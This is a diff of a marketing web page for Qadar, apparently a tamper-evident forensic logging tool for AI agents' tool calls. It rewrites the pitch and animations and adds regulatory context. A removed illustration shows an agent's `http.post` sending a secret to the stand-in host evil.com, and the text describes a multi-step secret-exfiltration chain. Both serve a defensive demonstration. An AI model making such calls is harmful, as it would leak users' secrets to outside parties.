@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<meta name="description" content="Qadar — the forensic black box for AI agents. Guardrails block in real time and miss multi-step attacks; Qadar PROVES, deterministically, what your agents actually did. Taint/IFC tracing + temporal ordering contracts, value-free cryptographic proof, tamper-evident ledger. Security-preview.">
+<meta name="description" content="Qadar — prove what your AI agents actually did, independently and deterministically, in a form your auditor accepts. An independent, tamper-evident forensic record of every tool-call chain: deterministic reconstruction across the multi-step chain, temporal ordering contracts, value-free cryptographic proof on a hash-chained ledger. Not the platform vendor grading its own homework. Security-preview.">
 <meta name="color-scheme" content="light">
 <meta name="theme-color" content="#f4f1ea">
 <title>Qadar — Case File QDR-0447 · The Forensic Black Box for AI Agents</title>
@@ -37,12 +37,14 @@
       <span aria-hidden="true">☰</span> Index
     </button>
     <nav class="nav-links" id="nav-links" aria-label="Table of contents">
-      <a href="#procedure">The procedure</a>
+      <a href="#pillars">The mandate</a>
+      <a href="#procedure">The reconstruction</a>
       <a href="#chain">Chain of custody</a>
       <a href="#contracts">Temporal contracts</a>
       <a href="#proof">Proof exhibit</a>
       <a href="#honesty">Limits &amp; ceiling</a>
       <a href="#foundation">Foundation</a>
+      <a href="#context">Regulatory context</a>
       <a href="#docket">On the docket</a>
       <a href="#bounty">Open investigation</a>
       <a class="nav-cta" href="../../../README.md">Dossier&nbsp;<span aria-hidden="true">→</span></a>
@@ -71,19 +73,21 @@
       <div class="cover-copy">
         <p class="section-label">Case&nbsp;File &mdash; Forensic Findings</p>
         <h1 id="hero-heading" class="display">
-          The forensic black box<br>
-          for AI agents.
+          Prove what your AI agents<br>
+          actually did.
         </h1>
         <p class="lede">
-          Guardrails try to <strong>block</strong> in real time and miss the
-          multi-step attack. Qadar <strong>proves</strong>, deterministically,
-          what your agents actually did. Two different jobs &mdash; Qadar does
-          the one nobody else does.
+          Independently. Deterministically. In a form your auditor accepts.
+          An <strong>independent, tamper-evident forensic record</strong> of
+          every tool-call chain &mdash; <strong>not the platform vendor grading
+          its own homework.</strong>
         </p>
         <p class="cover-tagline">
-          Follows sensitive data across the entire multi-step tool-call chain
-          and enforces temporal ordering contracts &mdash; with cryptographic,
-          value-free proof on a tamper-evident ledger.
+          <strong>ToolGuard blocks</strong> the dangerous call before it runs.
+          <strong>Qadar reconstructs</strong> the full data-dependency path
+          &mdash; what flowed where, in what order, under whose authority
+          &mdash; and locks it to a hash-chained ledger that cannot be silently
+          altered.
         </p>
 
         <div class="cover-actions">
@@ -99,7 +103,7 @@
           <span class="annot" aria-hidden="true">[note]</span>
           A real session shape &mdash; scenario <strong>S5</strong> in the BDD
           suite (<code>tests/test_qadar_bdd.py</code>). Five hops, one secret,
-          one CONFIRMED finding, full provenance path.
+          one CONFIRMED finding, full reconstructible provenance path.
         </p>
       </div>
 
@@ -124,134 +128,206 @@
   </section>
 
   <!-- ============================================================
-       SECTION 2 — THE PROCEDURE  (CSS-3D evidence-table workflow)
-       Two acts, one loop: ToolGuard BLOCKS · Qadar PROVES
+       SECTION 2 — THE THREE PILLARS  (the spine of the page)
+       INDEPENDENT · DETERMINISTIC RECONSTRUCTION · TAMPER-EVIDENT
+       All TRUE today; all rated HIGH-value by buyers.
+       ============================================================ -->
+  <section id="pillars" aria-labelledby="pillars-heading" class="pillars">
+    <div class="container">
+      <div class="section-head">
+        <span class="section-label">The Mandate &mdash; Three Things That Hold</span>
+        <h2 id="pillars-heading" class="h2">An audit-grade record, by construction.</h2>
+      </div>
+
+      <ol class="pillar-grid" aria-label="Three guarantees">
+        <li class="pillar">
+          <span class="pillar-no" aria-hidden="true">I.</span>
+          <h3 class="pillar-title">Independent</h3>
+          <p class="pillar-body">
+            Runs in <strong>your</strong> perimeter, out-of-process, as a
+            sidecar to the agent &mdash; independent of the agent platform
+            vendor. <strong>The audit trail is yours, not the
+            vendor&rsquo;s.</strong> No conflict of interest, no vendor grading
+            its own homework.
+          </p>
+          <span class="pillar-tag">regulated-procurement trust</span>
+        </li>
+        <li class="pillar">
+          <span class="pillar-no" aria-hidden="true">II.</span>
+          <h3 class="pillar-title">Deterministic reconstruction</h3>
+          <p class="pillar-body">
+            Reproducible. Replayable. <strong>What data flowed where, in what
+            order, under whose authority</strong> &mdash; across the entire
+            multi-step tool-call chain. Not an ML risk score. Not a vibe.
+            Reconstructible facts, identical on every replay (INV4).
+          </p>
+          <span class="pillar-tag">zero ML &middot; zero randomness</span>
+        </li>
+        <li class="pillar">
+          <span class="pillar-no" aria-hidden="true">III.</span>
+          <h3 class="pillar-title">Tamper-evident</h3>
+          <p class="pillar-body">
+            Every event is sealed to a <strong>hash-chained append-only
+            ledger</strong>. Altering a single past entry breaks the chain and
+            is <strong>detected</strong> by <code>session.verify_chain()</code>.
+            The record cannot be silently rewritten after the fact.
+          </p>
+          <span class="pillar-tag">Merkle-Damgård chaining</span>
+        </li>
+      </ol>
+    </div>
+  </section>
+
+  <!-- ============================================================
+       SECTION 3 — THE RECONSTRUCTION  (2D animation; the audit
+       packet rebuilds itself from the ledger, then tamper-evidence)
+       No perspective / preserve-3d — opacity + 2D transform + typing only.
        ============================================================ -->
   <section id="procedure" aria-labelledby="procedure-heading" class="procedure">
     <div class="container">
 
       <div class="section-head">
-        <span class="section-label">The Procedure &mdash; How the Case Is Made</span>
-        <h2 id="procedure-heading" class="h2">ToolGuard blocks the call.<br>Qadar proves the path.</h2>
+        <span class="section-label">The Reconstruction &mdash; Built From the Ledger</span>
+        <h2 id="procedure-heading" class="h2">The packet rebuilds itself,<br>event by event.</h2>
         <p class="section-sub">
-          A single pass, dramatized in two acts. First the guardrail
-          evaluates each tool-call at the gate &mdash; dangerous calls are
-          stamped <em>BLOCKED</em> before execution and routed to the reject
-          tray. The calls that pass become a ledger of evidence: Qadar then
-          traces the data-dependency path hop-by-hop and stamps a value-free
-          proof when taint reaches an unauthorized sink.
+          Each hop of the agent&rsquo;s tool-call chain reconstructs as an
+          evidence line &mdash; sealed with a short hash and a custody stamp.
+          Then the ledger proves it cannot lie about its own past: alter one
+          entry and the whole chain is caught. <strong>That is the
+          differentiator.</strong>
         </p>
       </div>
 
       <!-- Screen-reader description of the decorative animation below -->
       <p class="sr-only" id="procedure-desc">
-        Illustration of the mechanism, scenario S5. An agent emits an
-        http.post to an external host carrying a secret. ToolGuard&rsquo;s gate
-        classifies the call as exfiltration and stamps it BLOCKED; the call is
-        never executed and is moved to the rejected tray. A benign call then
-        passes the gate. Qadar lays the allowed calls as a chain &mdash;
-        s1 read_secret through s5 http.post &mdash; and draws the oxblood taint
-        thread along the data-dependency path; when taint reaches the
-        unauthorized egress it emits a CONFIRMED finding with an HMAC-SHA256
-        commitment on the tamper-evident ledger. Security-preview; an
-        illustration of the deterministic mechanism, not a live scan.
+        Illustration of the reconstruction, scenario S5. A forensic evidence
+        packet rebuilds itself from the hash-chained ledger, event by event.
+        Five hops appear in order &mdash; s1 read_secret, s2 compute_hash,
+        s3 db.cache, s4 file.write, s5 http.post &mdash; each line sealed with
+        a short hash and a green VERIFIED custody stamp. After the full chain
+        reconstructs, a single past entry is altered: it flickers and a red
+        TAMPERED, CHAIN BROKEN stamp lands on it, showing the hash chain
+        detects the change. The packet then resolves to CHAIN INTACT,
+        RECONSTRUCTION COMPLETE. This is a deterministic illustration of the
+        forensic mechanism from the BDD suite, not a live scan. Security-preview.
       </p>
 
-      <!-- THE 3D STAGE — decorative; the sr-only text above carries the meaning -->
-      <div class="pc-scene" aria-hidden="true">
-        <div class="pc-stage">
-          <div class="pc-table">
+      <!-- THE STAGE — 2D only; decorative; sr-only text above carries the meaning -->
+      <div class="recon-scene" aria-hidden="true">
+        <div class="recon-frame">
+          <div class="recon-header">
+            <span class="recon-title">FORENSIC PACKET &middot; QDR-0447</span>
+            <span class="recon-status" id="recon-status">reconstructing&hellip;</span>
+          </div>
 
-            <!-- zone labels -->
-            <span class="pc-zone pc-zone--guard">ToolGuard &middot; the gate</span>
-            <span class="pc-zone pc-zone--ledger">Qadar &middot; the ledger</span>
+          <!-- the five evidence lines (s1..s5) — typed/revealed in turn -->
+          <ol class="recon-log">
+            <li class="recon-line" data-hop="1">
+              <span class="recon-no">s1</span>
+              <code class="recon-tool">read_secret</code>
+              <span class="recon-hash">a49864cc</span>
+              <span class="recon-stamp recon-stamp--ok">&#10003;&nbsp;VERIFIED</span>
+            </li>
+            <li class="recon-line" data-hop="2">
+              <span class="recon-no">s2</span>
+              <code class="recon-tool">compute_hash</code>
+              <span class="recon-hash">7c2f9d10</span>
+              <span class="recon-stamp recon-stamp--ok">&#10003;&nbsp;VERIFIED</span>
+            </li>
+            <li class="recon-line" data-hop="3">
+              <span class="recon-no">s3</span>
+              <code class="recon-tool">db.cache</code>
+              <span class="recon-hash">3b18ef7a</span>
+              <span class="recon-stamp recon-stamp--ok">&#10003;&nbsp;VERIFIED</span>
+            </li>
+            <li class="recon-line" data-hop="4">
+              <span class="recon-no">s4</span>
+              <code class="recon-tool">file.write</code>
+              <span class="recon-hash">e60d24b1</span>
+              <span class="recon-stamp recon-stamp--ok">&#10003;&nbsp;VERIFIED</span>
+            </li>
+            <li class="recon-line recon-line--sink" data-hop="5">
+              <span class="recon-no">s5</span>
+              <code class="recon-tool">http.post</code>
+              <span class="recon-hash">9a4c17e8</span>
+              <span class="recon-stamp recon-stamp--ok">&#10003;&nbsp;VERIFIED</span>
+            </li>
+          </ol>
 
-            <!-- the gate checkpoint -->
-            <div class="pc-gate-base" aria-hidden="true"></div>
-            <div class="pc-gate-arm" aria-hidden="true"></div>
+          <!-- the money beat: a tamper attempt on s3 (a past entry) -->
+          <div class="recon-tamper" data-hop="3">
+            <span class="recon-stamp recon-stamp--broken">
+              <span class="rt-k">HASH MISMATCH</span>
+              <span class="rt-m">TAMPERED</span>
+              <span class="rt-s">CHAIN BROKEN &#10007;</span>
+            </span>
+          </div>
 
-            <!-- reject tray -->
-            <div class="pc-tray">
-              <span class="pc-tray-label">rejected &middot; never executed</span>
-            </div>
+          <!-- resolution banner -->
+          <div class="recon-banner">
+            <span class="recon-banner-line">CHAIN&nbsp;INTACT</span>
+            <span class="recon-banner-sep">&middot;</span>
+            <span class="recon-banner-line">RECONSTRUCTION&nbsp;COMPLETE</span>
+          </div>
+        </div>
+      </div>
 
-            <!-- the dangerous call: enters, blocked, sent to tray -->
-            <div class="pc-card pc-card--evil">
-              <span class="pc-card-no">call_07</span>
-              <code class="pc-card-tool">http.post</code>
-              <span class="pc-card-args">{ url: "evil.com",<br>body: secret }</span>
-              <div class="pc-stamp pc-stamp--blocked">
-                <span class="pc-stamp-k">TOOLGUARD &middot; EXFILTRATION</span>
-                <span class="pc-stamp-m">BLOCKED</span>
-                <span class="pc-stamp-s">denied before execution</span>
-              </div>
-            </div>
-
-            <!-- the benign call: passes the gate, seeds the ledger -->
-            <div class="pc-card pc-card--benign">
-              <span class="pc-card-no">call_08</span>
-              <code class="pc-card-tool">db.read</code>
-              <span class="pc-card-args">{ table: "orders" }</span>
-              <span class="pc-check pc-check--allowed">ALLOWED&nbsp;&#10003;</span>
-            </div>
-
-            <!-- the Qadar provenance chain (s1..s5) -->
-            <ol class="pc-chain">
-              <li class="pc-link" data-hop="1">
-                <span class="pc-link-no">s1</span>
-                <code class="pc-link-tool">read_secret</code>
-              </li>
-              <li class="pc-link" data-hop="2">
-                <span class="pc-link-no">s2</span>
-                <code class="pc-link-tool">compute_hash</code>
-              </li>
-              <li class="pc-link" data-hop="3">
-                <span class="pc-link-no">s3</span>
-                <code class="pc-link-tool">db.cache</code>
-              </li>
-              <li class="pc-link" data-hop="4">
-                <span class="pc-link-no">s4</span>
-                <code class="pc-link-tool">file.write</code>
-              </li>
-              <li class="pc-link pc-link--sink" data-hop="5">
-                <span class="pc-link-no">s5</span>
-                <code class="pc-link-tool">http.post</code>
-                <span class="pc-link-sink-note">unauthorized egress</span>
-                <div class="pc-stamp pc-stamp--confirmed">
-                  <span class="pc-stamp-k">FINDING &middot; TIER&nbsp;1</span>
-                  <span class="pc-stamp-m">CONFIRMED</span>
-                  <span class="pc-stamp-s">value-commitment match</span>
-                </div>
-              </li>
-            </ol>
-
-            <!-- the oxblood taint thread (draws across as taint propagates) -->
-            <div class="pc-taint">
-              <span class="pc-taint-line"></span>
-              <span class="pc-taint-glow"></span>
-            </div>
-
-            <!-- proof tag (drops at verdict) -->
-            <div class="pc-proof-tag">
-              <span>proof emitted</span>
-              <span>HMAC-SHA256 &middot; commitment a49864cc&hellip;</span>
-              <span>ledger verified&nbsp;&#10003;</span>
-            </div>
-
-          </div><!-- /.pc-table -->
-        </div><!-- /.pc-stage -->
-
-        <!-- reset veil ("next take" paper) — covers the loop seam -->
-        <div class="pc-veil"></div>
-      </div><!-- /.pc-scene -->
-
-      <p class="pc-caption">
+      <p class="recon-caption">
         <span class="annot annot--inline" aria-hidden="true">[illustration]</span>
         Scenario <strong>S5</strong> from the BDD suite, shown as a mechanical
-        illustration of the deterministic mechanism. The gate and the ledger
-        share one fail-closed philosophy. <strong>Security-preview.</strong>
+        illustration of the deterministic reconstruction. ToolGuard blocks the
+        dangerous call; Qadar reconstructs the path that led there and seals it
+        to a chain that betrays its own tampering. <strong>Security-preview.</strong>
       </p>
 
+    </div>
+  </section>
+
+  <!-- ============================================================
+       SECTION — REGULATORY CONTEXT  (sober, no fear-mongering;
+       stated as context, not a legal claim)
+       ============================================================ -->
+  <section id="context" aria-labelledby="context-heading" class="context">
+    <div class="container">
+      <div class="section-head">
+        <span class="section-label">The Context &mdash; Why an Audit-Grade Trail Now</span>
+        <h2 id="context-heading" class="h2">The obligation to <em>show your work</em> is becoming law.</h2>
+        <p class="section-sub">
+          Qadar is not a legal product and this is not legal advice. It is the
+          audit-grade evidence layer for obligations that increasingly demand
+          exactly this kind of record &mdash; stated here as context, not as a
+          compliance claim.
+        </p>
+      </div>
+
+      <div class="context-grid">
+        <article class="card context-card">
+          <span class="card-corner" aria-hidden="true"></span>
+          <h3 class="card-title">EU AI Act &mdash; Article 12</h3>
+          <p>
+            Requires <strong>automatic event logging</strong> and traceability
+            for high-risk AI systems, applying <strong>August 2026</strong>.
+            Qadar&rsquo;s deterministic, tamper-evident record of every
+            tool-call chain is the shape of evidence such obligations point at.
+          </p>
+        </article>
+        <article class="card context-card">
+          <span class="card-corner card-corner--archival" aria-hidden="true"></span>
+          <h3 class="card-title">DORA &mdash; ICT incident forensics</h3>
+          <p>
+            Financial entities must reconstruct <strong>what happened</strong>
+            during an ICT incident, with evidence that withstands scrutiny.
+            A replayable, hash-chained reconstruction of agent actions is built
+            for exactly that post-incident question.
+          </p>
+        </article>
+      </div>
+      <p class="context-foot">
+        <span class="annot annot--inline" aria-hidden="true">[context]</span>
+        Whether either regime applies to you depends on your role and
+        deployment. We state the context because <em>having the record before
+        you are asked for it</em> is the point &mdash; not a retrofit.
+      </p>
     </div>
   </section>
 
@@ -267,10 +343,11 @@
         <p class="section-sub">
           This is the attack that stateless, real-time guardrails miss:
           <em>read secret &rarr; transform &rarr; cache &rarr; egress</em>.
-          Each hop alone looks harmless. Qadar traces the full
-          data-dependency path across every intermediate hop and catches it
-          at the egress &mdash; with full provenance and value-free proof of
-          <em>how</em> the data moved, not just that it arrived.
+          Each hop alone looks harmless. Qadar <strong>reconstructs</strong>
+          the full data-dependency path across every intermediate hop and
+          catches it at the egress &mdash; with full provenance and value-free
+          proof of <em>how</em> the data moved, not just that it arrived. This
+          is what you would hand your auditor.
         </p>
       </div>
 
@@ -576,7 +653,7 @@
       <div class="also-blind">
         <span class="ab-label">Also blind to</span>
         <ul>
-          <li><strong>Implicit flows</strong> &mdash; information leaked through <em>which</em> tool was called or <em>when</em>, not argument values.</li>
+          <li><strong>Implicit flows</strong> &mdash; information revealed through <em>which</em> tool was called or <em>when</em>, not argument values.</li>
           <li><strong>Agent reasoning</strong> &mdash; model weights, context window, internal state. Qadar sees only the tool-call event stream.</li>
           <li><strong>Logic bombs</strong> &mdash; code benign at classification time that turns destructive at execution time.</li>
         </ul>
@@ -657,46 +734,35 @@
         <h2 id="docket-heading" class="h2">Where this is going.</h2>
         <p class="section-sub">
           Honest about what exists today and what does not. Everything below is
-          <strong>planned work</strong>, not current capability. What ships
-          today is the deterministic tracing, the three temporal contracts, and
-          the value-free proof you saw above. What follows is on the roadmap.
+          <strong>planned research</strong>, not current capability. What ships
+          today is the deterministic reconstruction, the three temporal
+          contracts, and the value-free proof you saw above.
         </p>
       </div>
 
-      <div class="docket-grid">
-        <article class="docket-card">
-          <span class="docket-tag" aria-hidden="true">PLANNED</span>
-          <h3 class="card-title">Quantified leakage, in bits</h3>
-          <p>
-            Today Qadar flags that tainted data reached an unauthorized sink
-            (a binary yes/no). We are building quantified information flow
-            (QIF) that will measure information movement as an <em>upper
-            bound in bits</em> &mdash; so a slow &ldquo;drip&rdquo;
-            exfiltration across many calls can be budgeted and bounded, not
-            merely detected. This will measure a bound; it will not assert a
-            quantity it cannot back.
-          </p>
-        </article>
-
-        <article class="docket-card">
-          <span class="docket-tag" aria-hidden="true">PLANNED</span>
-          <h3 class="card-title">A formally-verified core</h3>
-          <p>
-            We are formally verifying the engine&rsquo;s core &mdash; a
-            machine-checked soundness guarantee &mdash; so that
-            &ldquo;Qadar proves what your agents did&rdquo; becomes a
-            <em>theorem</em>, not a claim. Until that lands, the guarantee
-            is determinism and a tested reference implementation, not a
-            proof certificate.
-          </p>
-        </article>
+      <div class="docket-notes">
+        <p>
+          <span class="docket-tag" aria-hidden="true">RESEARCH</span>
+          Quantifying partial-flow leakage &mdash; moving from a binary
+          &ldquo;tainted data reached an unauthorized sink&rdquo; toward a
+          measured upper bound on information movement. Future work; not built,
+          and not asserted until it is.
+        </p>
+        <p>
+          <span class="docket-tag" aria-hidden="true">IN PROGRESS</span>
+          We are formally verifying the deterministic core &mdash; a
+          machine-checked soundness guarantee so the reconstruction can be
+          trusted at the level of a theorem, not just a tested reference
+          implementation. Until it lands, the guarantee is determinism and a
+          tested implementation.
+        </p>
       </div>
 
       <p class="docket-foot">
         <span class="annot annot--inline" aria-hidden="true">[classified]</span>
-        Neither capability above is built. Both appear here, in future tense,
-        precisely because overclaiming on a security product destroys the one
-        asset that matters: trust.
+        Neither line above is a shipped capability. They appear here, in future
+        tense, precisely because overclaiming on a security product destroys the
+        one asset that matters: trust.
       </p>
     </div>
   </section>
